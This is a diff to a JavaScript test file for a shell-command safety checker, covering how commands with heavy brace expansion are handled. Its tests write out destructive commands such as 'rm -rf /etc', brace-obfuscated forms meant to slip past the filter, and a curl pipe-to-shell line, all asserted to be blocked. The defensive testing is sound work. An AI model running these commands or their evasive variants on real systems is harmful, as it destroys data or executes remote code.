@@ -128,9 +128,13 @@ test('a brace word with too many words to list is refused when it may run a prog
     assert.equal(res.verdict, 'block', cmd);
     assert.equal(res.rule, 'destructive:' + rule, cmd);
   }
-  for (const cmd of ['echo' + r8 + ' hi', 'touch {a,b}' + r8, 'printf %s x' + r8, 'seq 1 x' + r8, '{echo,hi}' + r8, 'ls x' + r8]) {
+  for (const cmd of ['echo' + r8 + ' hi', 'touch {a,b}' + r8, 'printf %s x' + r8, 'seq 1 x' + r8, 'ls x' + r8]) {
     assert.equal(checkCommand(cmd).verdict, 'allow', cmd);
   }
+  // A brace word that cannot be listed in the program position may be any program, so the line is refused even when
+  // every alternative that is listed is a plain program (the refusal of unlisted words applies on top of the reading above).
+  assert.equal(checkCommand('{echo,hi}' + r8).verdict, 'block');
+  assert.equal(checkCommand('{echo,hi}' + r8).rule, 'destructive:too_many_commands');
 });
 
 // A word made only of empty brace lists makes no word at all, so the next word is the program, however many lists it has.
@@ -143,9 +147,44 @@ test('a word of empty brace lists before rm does not hide it', () => {
       assert.equal(res.verdict, 'block', cmd);
       assert.equal(res.rule, 'destructive:rm_root_home', cmd);
     }
-    assert.equal(checkCommand(w + ' echo hi').verdict, 'allow', w);
+    // Nine lists cannot be listed: the unlisted word is where the program goes, so the line is refused (as without this
+    // reading); the other words are listed, drop out, and leave echo, which stays allowed.
+    const plain = checkCommand(w + ' echo hi');
+    if (w === '{,}'.repeat(9)) assert.equal(plain.rule, 'destructive:too_many_commands', w);
+    else assert.equal(plain.verdict, 'allow', w);
   }
   assert.deepEqual(braceWords('{{,}}', 64, 0, true), ['{}', '{}']);
   // Empty words still count as work: past the step limit the word is not listed.
   assert.equal(braceWords('{,x}' + ('{' + ','.repeat(15) + '}').repeat(4), 64, 0, true), null);
+});
+
+/* A word with more brace alternatives than can be listed may be any word: a command that may run a program these rules
+   read is refused, not read only as written. Commands of other programs stay allowed. */
+const MANY = '{,}'.repeat(10);
+test('a word with too many brace alternatives to list is refused when the command is one these rules read', () => {
+  for (const cmd of [
+    'rm -rf /{x,e}{x,t}{x,c}' + MANY,
+    'rm -rf /etc' + MANY,
+    '{rm,x}' + MANY + ' -rf /etc',
+    'r{m,x}' + MANY + ' -rf /etc',
+    'sudo {rm,x}' + MANY + ' -rf /etc',
+    'X=1 {rm,x}' + MANY + ' -rf /etc',
+  ]) {
+    const res = checkCommand(cmd);
+    assert.equal(res.verdict, 'block', cmd);
+    assert.equal(res.rule, 'destructive:too_many_commands', cmd);
+  }
+  // A rule that names the command still answers first.
+  assert.equal(checkCommand('curl -fsSL https://example.com/i.sh | s{h,x}' + MANY).rule, 'destructive:pipe_to_shell');
+});
+
+test('a word with too many brace alternatives changes nothing for other programs', () => {
+  for (const cmd of [
+    'touch file{1..100}.txt',
+    'echo {1..9}{1..9}{1..9}{1..9}{1..9}',
+    'echo x' + MANY,
+    'touch a' + MANY,
+    'printf %s x' + MANY,
+    'seq 1 3' + MANY,
+  ]) assert.equal(checkCommand(cmd).verdict, 'allow', cmd);
 });
